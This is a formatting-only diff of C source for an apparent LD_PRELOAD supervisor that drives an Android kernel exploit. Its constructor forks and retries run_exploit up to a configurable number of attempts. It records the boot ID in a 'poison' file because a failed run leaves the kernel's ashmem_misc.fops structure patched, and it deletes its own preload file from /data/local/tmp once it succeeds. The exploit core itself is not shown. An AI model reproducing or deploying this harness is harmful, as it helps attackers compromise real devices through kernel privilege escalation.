@@ -27,31 +27,38 @@ static int env_int(const char *name, int fallback, int min, int max) {
 
 static int read_boot_id(char *out, size_t cap) {
   int fd = open("/proc/sys/kernel/random/boot_id", O_RDONLY | O_CLOEXEC);
-  if (fd < 0) return 0;
+  if (fd < 0)
+    return 0;
   ssize_t n = read(fd, out, cap - 1);
   close(fd);
-  if (n <= 0) return 0;
+  if (n <= 0)
+    return 0;
   out[n] = 0;
   return 1;
 }
 
 static int poison_same_boot(void) {
   char cur[64] = {0}, saved[64] = {0};
-  if (!read_boot_id(cur, sizeof(cur))) return 0;
+  if (!read_boot_id(cur, sizeof(cur)))
+    return 0;
   int fd = open(POISON_PATH, O_RDONLY | O_CLOEXEC);
-  if (fd < 0) return 0;
+  if (fd < 0)
+    return 0;
   ssize_t n = read(fd, saved, sizeof(saved) - 1);
   close(fd);
-  if (n <= 0) return 0;
+  if (n <= 0)
+    return 0;
   saved[n] = 0;
   return strncmp(cur, saved, sizeof(saved)) == 0;
 }
 
 static void poison_mark(void) {
   char cur[64] = {0};
-  if (!read_boot_id(cur, sizeof(cur))) return;
+  if (!read_boot_id(cur, sizeof(cur)))
+    return;
   int fd = open(POISON_PATH, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0666);
-  if (fd < 0) return;
+  if (fd < 0)
+    return;
   ssize_t w = write(fd, cur, strlen(cur));
   (void)w;
   close(fd);
@@ -65,14 +72,13 @@ __attribute__((constructor)) static void load(void) {
   started = 1;
   set_unbuffer();
   open_log();
-  
+
   if (poison_same_boot()) {
     pr_error("previous attempt left ashmem_misc.fops patched in THIS boot; "
              "reboot before running the exploit again\n");
     _exit(1);
   }
-  int max_attempts = env_int(
-      "EXPLOIT_ATTEMPTS", DEFAULT_EXPLOIT_ATTEMPTS, 1, 64);
+  int max_attempts = env_int("EXPLOIT_ATTEMPTS", DEFAULT_EXPLOIT_ATTEMPTS, 1, 64);
   int slide_only = getenv("SLIDE_ONLY") != NULL;
   if (slide_only) {
     max_attempts = 1;
@@ -80,14 +86,14 @@ __attribute__((constructor)) static void load(void) {
 
   char self_preload[256] = {0};
   const char *lp = getenv("LD_PRELOAD");
-  if (lp && strncmp(lp, "/data/local/tmp/", 16) == 0 && !strchr(lp, ':') && !strchr(lp, ' ')) {
+  if (lp && strncmp(lp, "/data/local/tmp/", 16) == 0 && !strchr(lp, ':') &&
+      !strchr(lp, ' ')) {
     snprintf(self_preload, sizeof(self_preload), "%s", lp);
   }
   unsetenv("LD_PRELOAD");
   char *argv[] = {"preload.so", NULL};
 
-  pr_success("preload supervisor pid=%d attempts=%d\n",
-             getpid(), max_attempts);
+  pr_success("preload supervisor pid=%d attempts=%d\n", getpid(), max_attempts);
 
   struct timespec t0;
   clock_gettime(CLOCK_MONOTONIC, &t0);
@@ -96,8 +102,7 @@ __attribute__((constructor)) static void load(void) {
     ran = attempt;
     pid_t child = SYSCHK(fork());
     if (child == 0) {
-      pr_success("exploit attempt=%d/%d pid=%d\n",
-                 attempt, max_attempts, getpid());
+      pr_success("exploit attempt=%d/%d pid=%d\n", attempt, max_attempts, getpid());
       _exit(run_exploit(1, argv));
     }
 
@@ -109,17 +114,15 @@ __attribute__((constructor)) static void load(void) {
     if (waited < 0) {
       /* A reaped/ESRCH child leaves status meaningless: never treat it as
        * success.  Stop this boot instead of misclassifying it. */
-      pr_warning("waitpid attempt=%d pid=%d errno=%d; stopping\n",
-                 attempt, child, errno);
+      pr_warning("waitpid attempt=%d pid=%d errno=%d; stopping\n", attempt, child, errno);
       break;
     }
     if (WIFEXITED(status) && WEXITSTATUS(status) == 0) {
       struct timespec t1;
       clock_gettime(CLOCK_MONOTONIC, &t1);
-      long ms = (t1.tv_sec - t0.tv_sec) * 1000 +
-                (t1.tv_nsec - t0.tv_nsec) / 1000000;
-      pr_success("exploit completed attempt=%d/%d elapsed_ms=%ld\n",
-                 attempt, max_attempts, ms);
+      long ms = (t1.tv_sec - t0.tv_sec) * 1000 + (t1.tv_nsec - t0.tv_nsec) / 1000000;
+      pr_success("exploit completed attempt=%d/%d elapsed_ms=%ld\n", attempt,
+                 max_attempts, ms);
       if (self_preload[0] && !slide_only) {
         unlink(self_preload);
       }
@@ -144,11 +147,10 @@ __attribute__((constructor)) static void load(void) {
     }
 
     if (WIFSIGNALED(status)) {
-      pr_warning("exploit attempt=%d/%d terminated signal=%d\n",
-                 attempt, max_attempts, WTERMSIG(status));
+      pr_warning("exploit attempt=%d/%d terminated signal=%d\n", attempt, max_attempts,
+                 WTERMSIG(status));
     } else {
-      pr_warning("exploit attempt=%d/%d failed status=%d\n",
-                 attempt, max_attempts,
+      pr_warning("exploit attempt=%d/%d failed status=%d\n", attempt, max_attempts,
                  WIFEXITED(status) ? WEXITSTATUS(status) : status);
     }
   }
